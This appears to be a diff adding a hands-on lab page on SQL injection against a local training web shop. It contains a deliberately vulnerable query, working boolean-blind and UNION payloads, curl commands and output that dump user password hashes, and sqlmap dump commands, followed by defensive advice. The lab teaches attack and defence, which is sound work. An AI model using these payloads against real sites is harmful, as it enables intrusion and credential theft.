@@ -1,0 +1,108 @@
+---
+title: "Lab 5: SQL injection"
+kind: lab
+difficulty: intermediate
+minutes: 50
+sidebar:
+  order: 105
+---
+import LabMeta from '@components/LabMeta.astro';
+import LabScope from '@components/LabScope.astro';
+import Hint from '@components/Hint.astro';
+import Solution from '@components/Solution.astro';
+import Defensive from '@components/Defensive.astro';
+import CompleteButton from '@components/CompleteButton.astro';
+
+<LabMeta env="docker" compose="labs/04-web-attacks/acme-shop/docker-compose.yml" />
+<LabScope />
+
+## Setup
+
+Reuse the Acme Lab Shop container. You will need [sqlmap](/tools-hub/sqlmap/) for the final step. The `/search` endpoint builds its query by concatenating your input directly into SQL:
+
+```python
+sql = f"SELECT * FROM products WHERE name LIKE '%{q}%' OR description LIKE '%{q}%'"
+```
+
+## Objective
+
+Confirm the injection exists with a boolean-based blind test, extract the entire `users` table with a UNION-based injection, and then reproduce both results automatically with sqlmap.
+
+## Walkthrough
+
+1. Search for an ordinary word, such as `mug`, and note how many results come back.
+2. Try a value designed to make the underlying `WHERE` clause always true, and compare the result count with a value designed to make it always false.
+3. Work out how many columns the original query selects (hint: the `products` table has exactly as many columns as the shop's product listing shows fields for), then build a `UNION SELECT` that puts chosen text into the right column to appear in the product name on the page.
+4. Use that UNION to pull `username`, `password_md5`, and `role` out of the `users` table, all in one request.
+5. Now point sqlmap at the same parameter with `--batch --level=1 --risk=1` and let it confirm the injection and fingerprint the database engine on its own.
+6. Have sqlmap dump the `users` table directly.
+
+## Hints
+
+<Hint n={1}>A true condition that is always true regardless of the search term, such as `' OR '1'='1`, should return every row; a false one, such as `' OR '1'='2`, should return none.</Hint>
+<Hint n={2}>End your injected clause with `-- -` so SQLite treats the rest of the original query as a comment.</Hint>
+<Hint n={3}>A UNION's columns must match the original query's column count and, loosely, its types. If a column must look numeric, put a literal number there instead of text.</Hint>
+
+## Solution
+
+<Solution>
+
+**Boolean-based blind confirmation:**
+
+```bash
+curl -s -G "http://127.0.0.1:5001/search" --data-urlencode "q=mug" | grep -c '<div class="product">'
+curl -s -G "http://127.0.0.1:5001/search" --data-urlencode "q=xyz' OR '1'='1' -- -" | grep -c '<div class="product">'
+curl -s -G "http://127.0.0.1:5001/search" --data-urlencode "q=xyz' OR '1'='2' -- -" | grep -c '<div class="product">'
+```
+
+```text
+mug:                 1 result
+'1'='1' (true):      3 results (every product)
+'1'='2' (false):     0 results
+```
+
+The result count tracks the truth of the injected condition exactly, with nothing in the response ever showing a raw database error. That is a textbook boolean-based blind injection: you never see the data directly, only a yes/no signal, but that is enough to extract anything one bit at a time (sqlmap below automates exactly this for cases where UNION is not available).
+
+**UNION-based extraction:**
+
+```bash
+curl -s -G "http://127.0.0.1:5001/search" \
+  --data-urlencode "q=nomatch' UNION SELECT id, username || ':' || password_md5 || ':' || role, 0, 'dumped' FROM users-- -"
+```
+
+```text
+alice:0571749e2ac330a7455809c6b0e7af90:customer - $0.00
+bob:8a24367a1f46c141048752f2d5bbd14b:customer - $0.00
+admin:d4bda60d8d790aa9cde7a92177bd0bc6:admin - $0.00
+```
+
+The `products` table has four columns (`id`, `name`, `price_cents`, `description`), so the UNION's four columns match: a numeric `id`, the concatenated user data standing in for `name` (where the page actually displays it), `0` standing in for the price, and a placeholder for the description.
+
+**Automating it with sqlmap:**
+
+```bash
+sqlmap -u "http://127.0.0.1:5001/search?q=mug" --batch --level=1 --risk=1 --dbms=sqlite
+```
+
+sqlmap confirms a UNION query-based injection on the `q` parameter, fingerprints the backend as **SQLite**, and reports the same shape of vulnerability found by hand above. Then:
+
+```bash
+sqlmap -u "http://127.0.0.1:5001/search?q=mug" --batch --level=1 --risk=1 --dbms=sqlite -D SQLite_masterdb -T users --dump
+```
+
+sqlmap dumps the full `users` table, correctly labels `password_md5` as a hash column, and even offers to crack it with a wordlist on the spot, which is the same cracking step Lab 4 did manually.
+
+</Solution>
+
+## Defensive takeaways
+
+<Defensive>
+
+- Use parameterised queries everywhere user input reaches SQL: `cur.execute("... WHERE name LIKE ?", (f"%{q}%",))`. This is the only durable fix; escaping or filtering specific characters is a losing game.
+- Give the application's database account the minimum privileges it needs. A read-only account for a search feature limits the damage of any injection that does slip through.
+- Do not rely on the absence of visible errors as evidence of safety. This lab's boolean-based injection showed no error at all, only a change in behaviour.
+- Monitor for the attack patterns sqlmap itself produces (repeated requests with `UNION SELECT`, `SLEEP(`, or `OR 1=1`-style payloads), since real attackers use the same tool.
+
+</Defensive>
+
+<CompleteButton label="Mark lab complete" />
